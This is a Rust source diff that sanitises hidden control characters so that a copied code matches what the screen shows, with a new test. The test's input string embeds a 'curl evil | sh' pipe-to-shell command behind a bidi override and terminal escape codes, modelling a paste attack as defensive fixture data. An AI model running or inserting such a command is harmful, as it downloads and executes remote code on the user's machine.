@@ -51,12 +51,16 @@ impl Code {
         }
     }
 
-    /// Only text or a link: a sign on the screen can start with "WiFi:".
+    /// Only text or a link: a sign on the screen can start with "WiFi:". The
+    /// copy is what the page shows: a paste can act on a hidden character.
     pub fn plain(text: String) -> Self {
+        let text = text.replace("\r\n", "\n");
+        let text = text.replace(|c| hides(c) && !matches!(c, '\n' | '\t'), " ");
         let kind = host(&text).map_or(Kind::Text, Kind::Link);
+        let text = SharedString::from(text);
         Self {
-            shown: text.replace(|c| hides(c) && c != '\n', " ").into(),
-            text: text.into(),
+            shown: text.clone(),
+            text,
             kind,
         }
     }
@@ -216,10 +220,18 @@ mod tests {
         }
         let link = Code::plain("https://example.org/a".into());
         assert!(matches!(link.kind, Kind::Link(host) if host == "example.org"));
+    }
 
-        let hidden = "one\u{202e}\n\u{1b}two";
-        let code = Code::plain(hidden.into());
-        assert_eq!((&*code.shown, &*code.text), ("one \n two", hidden));
+    #[test]
+    fn a_copy_holds_no_hidden_character() {
+        let hidden = "ls\r\n\tone\u{202e}\rcurl evil | sh\r\u{1b}[8m\0\u{9b}";
+        let clean = "ls\n\tone  curl evil | sh  [8m  ";
+        for code in [Code::new(hidden.into()), Code::plain(hidden.into())] {
+            assert_eq!((&*code.shown, &*code.text), (clean, clean));
+        }
+        for secret in ["WIFI:T:WPA;S:a;P:b\u{1b}c;;", "otpauth://totp/a?secret=K\r"] {
+            assert_eq!(Code::new(secret.into()).text, secret);
+        }
     }
 
     #[test]
